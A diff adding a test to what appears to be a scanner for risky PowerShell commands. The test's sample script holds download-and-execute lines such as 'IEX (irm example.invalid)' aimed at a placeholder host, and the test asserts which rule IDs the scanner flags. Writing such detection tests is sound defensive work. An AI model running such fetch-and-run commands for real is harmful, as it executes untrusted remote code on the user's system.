@@ -49,6 +49,20 @@ def test_powershell_commands(tmp_path):
     assert "A" * 32 not in json.dumps(report)
 
 
+def test_powershell_direct_response_vs_unrelated_input(tmp_path):
+    (tmp_path / "sample.ps1").write_text("""
+function Demo {
+    IEX (irm example.invalid)
+    Invoke-Expression (Invoke-WebRequest example.invalid).Content
+    IEX (Get-Content 'irm')
+    Invoke-WebRequest example.invalid
+}
+""")
+    report = scan(tmp_path)
+    assert report["status"] == "complete"
+    assert [r["rule_id"] for r in report["findings"]] == ["RUN006", "RUN006", "RUN002"]
+
+
 def test_comments_strings_unrelated_commands_and_normal_operations(tmp_path):
     examples = {
         "file.ps1": """# Start-Process app -WindowStyle Hidden
